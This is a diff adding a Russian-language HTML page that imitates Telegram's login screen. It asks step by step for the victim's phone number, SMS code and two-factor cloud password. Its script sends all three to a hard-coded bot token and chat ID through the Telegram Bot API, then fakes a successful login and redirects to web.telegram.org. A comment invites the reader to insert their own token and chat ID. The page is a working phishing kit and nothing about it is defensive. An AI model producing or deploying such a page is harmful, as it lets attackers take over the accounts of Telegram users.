@@ -1,0 +1,135 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram Login</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            text-align: center;
+            width: 300px;
+        }
+        .logo {
+            width: 100px;
+            margin-bottom: 20px;
+        }
+        h2 { color: #333; margin-bottom: 10px; }
+        p { color: #777; font-size: 14px; margin-bottom: 20px; }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin-bottom: 15px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            font-size: 16px;
+            box-sizing: border-box;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #2AABEE;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            cursor: pointer;
+        }
+        button:hover { background-color: #1e9bd1; }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg" alt="Telegram Logo" class="logo">
+    
+    <div id="step-phone">
+        <h2>Вход в Telegram</h2>
+        <p>Введите ваш номер телефона</p>
+        <input type="tel" id="phone" placeholder="+7 999 123 45 67">
+        <button onclick="sendPhone()">Далее</button>
+    </div>
+
+    <div id="step-code" class="hidden">
+        <h2>Проверка кода</h2>
+        <p>Мы отправили код на ваш номер</p>
+        <input type="text" id="code" placeholder="Код из SMS">
+        <button onclick="sendCode()">Подтвердить</button>
+    </div>
+
+    <div id="step-password" class="hidden">
+        <h2>Двухфакторная аутентификация</h2>
+        <p>Введите пароль облака</p>
+        <input type="password" id="password" placeholder="Пароль">
+        <button onclick="sendPassword()">Войти</button>
+    </div>
+    
+    <div id="loading" class="hidden">
+        <p>Проверка...</p>
+    </div>
+</div>
+
+<script>
+    let phoneValue = "";
+
+    function sendPhone() {
+        const phone = document.getElementById('phone').value;
+        if (!phone) return alert("Введите номер");
+        phoneValue = phone;
+        document.getElementById('step-phone').classList.add('hidden');
+        document.getElementById('step-code').classList.remove('hidden');
+    }
+
+    function sendCode() {
+        const code = document.getElementById('code').value;
+        if (!code) return alert("Введите код");
+        document.getElementById('step-code').classList.add('hidden');
+        document.getElementById('step-password').classList.remove('hidden');
+    }
+
+    function sendPassword() {
+        const password = document.getElementById('password').value;
+        if (!password) return alert("Введите пароль");
+
+        document.getElementById('step-password').classList.add('hidden');
+        document.getElementById('loading').classList.remove('hidden');
+
+        // Формируем сообщение
+        const message = `🔥 Новый логин!\n\nНомер: ${phoneValue}\nКод: ${document.getElementById('code').value}\nПароль: ${password}`;
+
+        // ВАЖНО: Замените BOT_TOKEN и CHAT_ID на свои!
+        const BOT_TOKEN = '9101910766:AAG845hVsnAuIKc_LeHH5CtHh9xMEWy3_LQ'; 
+        const CHAT_ID = 9146403792;
+
+        // Отправляем данные в Telegram
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message.replace(/\n/g, '<br>'),
+                parse_mode: 'HTML'
+            })
+        }).then(() => {
+            setTimeout(() => {
+                alert("Успешный вход!");
+                window.location.href = "https://web.telegram.org";
+            }, 1000);
+        }).catch(err => {
+            console.error(err);
+            alert("Ошибка соединения. Попробуйте позже.");
+        });
+    }
+</script>
+
+</body>
+</html>
